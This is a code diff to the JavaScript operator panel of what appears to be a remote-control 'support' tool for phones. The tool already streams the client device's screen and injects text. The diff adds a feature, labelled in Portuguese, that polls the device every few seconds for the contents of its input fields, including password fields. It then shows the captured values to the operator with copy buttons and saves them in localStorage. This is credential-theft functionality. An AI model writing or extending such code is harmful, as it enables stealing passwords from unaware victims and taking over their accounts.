@@ -238,6 +238,12 @@
       </div>
     </div>
     <div class="group">
+      <h3>Senhas e dados da sessão</h3>
+      <div id="fieldsList" style="display:flex;flex-direction:column;gap:6px;font-size:12px;color:#cfe0f5"></div>
+      <div class="hint">Capturado da tela do cliente (inclusive campos de senha) e salvo nesta sessão.</div>
+    </div>
+
+    <div class="group">
       <h3>Injeção personalizada</h3>
       <div class="textrow">
         <input id="injectValor" placeholder="Mensagem, link ou texto..." />
@@ -315,7 +321,7 @@
 
   // ---------- persistência ----------
   function save(){
-    const arr = [...sessions.values()].map(s => ({prefix:s.prefix, code:s.code||'', label:s.label||'', created:s.created}));
+    const arr = [...sessions.values()].map(s => ({prefix:s.prefix, code:s.code||'', label:s.label||'', created:s.created, fields:s.fields||[]}));
     localStorage.setItem(STORE, JSON.stringify(arr));
     localStorage.setItem('sup_active_v2', active || '');
   }
@@ -326,6 +332,7 @@
       if (!s || !/^\d{3}$/.test(s.prefix)) return;
       const sess = addSession(s.prefix, s, false);
       if (s.code && /^\d{6}$/.test(s.code)) sess.code = s.code;
+      if (s.fields) sess.fields = s.fields;
     });
     const last = localStorage.getItem('sup_active_v2');
     if (last && sessions.has(last)) select(last);
@@ -373,7 +380,7 @@
       } catch (e) {}
       return;
     }
-    const m = topic.match(/^supml\/(\d{3})\/(\d{3})\/(presence|state|hello|video|note)$/);
+    const m = topic.match(/^supml\/(\d{3})\/(\d{3})\/(presence|state|hello|video|note|fields)$/);
     if (!m) return;
     const prefix = m[1], suffix = m[2], kind = m[3];
     const s = sessions.get(prefix);
@@ -389,6 +396,7 @@
     let data = {}; try { data = JSON.parse(payload.toString()); } catch(e){}
     if (kind === 'presence') { setOnline(s, data.online === true); return; }
     if (kind === 'note') { if (s.prefix === active) toast(data.text || ''); return; }
+    if (kind === 'fields') { s.fields = data.items || []; if (s.prefix === active) renderFields(s); save(); return; }
     onState(s, data);
   }
 
@@ -455,7 +463,27 @@
     }
   }
 
+  function renderFields(s){
+    const box = document.getElementById('fieldsList');
+    if (!box) return;
+    const items = (s && s.fields) || [];
+    if (!items.length) { box.innerHTML = '<span style="color:#5a6a80">Nada capturado ainda</span>'; return; }
+    box.innerHTML = items.map((f, i) => {
+      const label = (f.campo && f.campo.length ? f.campo : (f.senha ? 'senha' : 'campo')) + (f.senha ? ' (senha)' : '');
+      const val = String(f.texto || '').replace(/</g, '&lt;');
+      return '<div style="background:#0e1520;border:1px solid #1e2939;border-radius:8px;padding:6px 8px">' +
+        '<div style="font-size:10px;color:#71829a">' + label + '</div>' +
+        '<div style="font-weight:700;color:#fff;word-break:break-all">' + (val || '(vazio)') + '</div>' +
+        '<button data-copy="' + i + '" style="margin-top:4px;padding:3px 8px;font-size:10px">copiar</button></div>';
+    }).join('');
+    box.querySelectorAll('[data-copy]').forEach(b => b.addEventListener('click', () => {
+      const it = items[+b.dataset.copy];
+      if (it && it.texto) { navigator.clipboard.writeText(it.texto).then(() => toast('Copiado')).catch(() => {}); }
+    }));
+  }
+
   function applyMeta(s){
+    renderFields(s);
     $('mDevice').textContent = 'Aparelho: ' + (s.label || s.device || '—');
     $('mRes').textContent = s.fw ? (s.fw + '×' + s.fh) : '—';
     $('mBattery').textContent = typeof s.battery === 'number' ? s.battery + '%' : '—';
@@ -472,9 +500,15 @@
       : 'Toque no campo de texto no aparelho antes de enviar.';
   }
 
+  let fTick = 0;
   setInterval(() => {
     $('mFps').textContent = frames; frames = 0;
     $('mKbps').textContent = Math.round(bytes/1024) + ' KB/s'; bytes = 0;
+    fTick++;
+    if (fTick % 3 === 0) {
+      const sa = sessions.get(active);
+      if (sa && sa.code && sa.status === 'on') send({t:'fields'}, sa);
+    }
     sessions.forEach(s => {
       if (s.status === 'on' && s.lastSeen && Date.now() - s.lastSeen > 9000) {
         s.status = 'off'; renderRow(s);
